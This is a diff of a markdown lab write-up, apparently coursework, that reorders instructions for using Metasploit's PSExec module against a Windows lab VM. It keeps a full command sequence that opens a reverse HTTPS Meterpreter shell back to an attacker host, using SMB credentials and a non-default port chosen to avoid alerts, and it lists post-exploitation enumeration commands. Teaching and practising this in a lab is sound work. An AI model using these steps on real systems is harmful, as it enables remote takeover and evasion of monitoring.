@@ -15,25 +15,13 @@
 3. Disable the Windows Firewall on the target VM for this lab exercise
 
 # 🌲Steps🌲
-## 🌹Kali🌹 
-### ⚡1. Search for and configure the PSExec module in Metasploit⚡
-### ⚡2. Set all required options (RHOST, SMBUSER, SMBPASS) and verify with show options⚡
-### ⚡3. Use a Meterpreter payload: windows/x64/meterpreter/reverse_https⚡
-### ⚡4. Use a non-default port (not 4444) to avoid triggering common alerts⚡
-### ⚡5. Execute the module and verify the Meterpreter session is established⚡
-### ⚡6. Run getuid to confirm your user security context⚡
-* `msfconsole -q`
-
-   * `use exploit/windows/smb/psexec`
-   * `set payload windows/x64/meterpreter/reverse_https`
-
-   * `set RHOST 10.0.17.66`
-   * `set SMBUSER champuser`
-   * `set SMBPASS <champuser's password>`
-   * `set LHOST 10.0.17.49`
-   * `set LPORT 8443`
-   * `exploit`
-### ⚡7. Execute the following enumeration commands in Meterpreter and document each:⚡
+1. Search for and configure the PSExec module in Metasploit⚡
+2. Set all required options (RHOST, SMBUSER, SMBPASS) and verify with show options⚡
+3. Use a Meterpreter payload: windows/x64/meterpreter/reverse_https⚡
+4. Use a non-default port (not 4444) to avoid triggering common alerts⚡
+5. Execute the module and verify the Meterpreter session is established⚡
+6. Run getuid to confirm your user security context⚡
+7. Execute the following enumeration commands in Meterpreter and document each:⚡
    * ipconfig
    * sysinfo
    * ps
@@ -41,6 +29,19 @@
    * 5 additional enumeration commands of your choice
 
 <img width="473" height="106" alt="image" src="https://github.com/user-attachments/assets/d2205f25-300a-48dd-b621-89b09e860d3e" />
+
+## 🌹Kali Machine🌹 
+### ⚡Set up PSExec in Metasploit⚡
+* `msfconsole -q`
+   * `use exploit/windows/smb/psexec`
+   * `set payload windows/x64/meterpreter/reverse_https`
+   * `set RHOST 10.0.17.66`
+   * `set SMBUSER champuser`
+   * `set SMBPASS <champuser's password>`
+   * `set LHOST 10.0.17.49`
+   * `set LPORT 8443`
+   * `exploit`
+
 
 # 💯Submission💯 
 <img width="474" height="265" alt="image" src="https://github.com/user-attachments/assets/46e06259-c012-4062-bad8-66d78f8314e3" />
